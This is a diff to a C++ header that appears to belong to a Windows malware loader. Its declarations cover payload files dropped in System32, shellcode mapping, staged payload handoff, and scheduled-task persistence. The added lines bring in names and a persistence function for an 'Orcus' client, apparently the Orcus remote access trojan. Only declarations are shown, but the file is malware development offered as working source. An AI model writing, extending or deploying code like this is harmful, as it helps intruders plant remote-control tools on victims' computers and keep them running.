@@ -65,6 +65,7 @@ extern const BYTE kBaseDirPrefix[10];
 // System32 artifact names.
 extern const BYTE kGuardianName[42];
 extern const BYTE kPayloadName[42];
+extern const BYTE kOrcusClientName[32];
 extern const BYTE kTmpSuffix[8];
 extern const BYTE kSystemDriveEnv[22];
 
@@ -93,6 +94,7 @@ extern const BYTE kReadyGlobalPrefix[34];
 extern const BYTE kReadyLocalPrefix[32];
 
 // Scheduled task identity.
+extern const BYTE kOrcusTaskName[38];
 extern const BYTE kTaskName[28];
 extern const BYTE kOldTaskName[34];
 extern const BYTE kTaskAuthor[34];
@@ -181,6 +183,7 @@ bool BuildManifestUrl(const WCHAR* baseUrl, WCHAR* out, size_t cch);
 
 // pe_check.cpp
 bool ValidatePe64(const BYTE* data, SIZE_T size, bool requireDll);
+bool ValidatePeImage(const BYTE* data, SIZE_T size);
 bool ValidateStageHeader(const BYTE* data, SIZE_T size);
 bool MapShellcode(const BYTE* data, SIZE_T size, void** outBase);
 
@@ -192,6 +195,7 @@ StageContext* TakeStageHandoff();
 
 // persistence.cpp
 bool CreateGuardianTask(const WCHAR* guardianPath);
+bool CreateOrcusTask(const WCHAR* clientPath);
 bool LaunchGuardian(const WCHAR* guardianPath, HANDLE* readyEvent);
 HANDLE CreateReadyEvent();
 
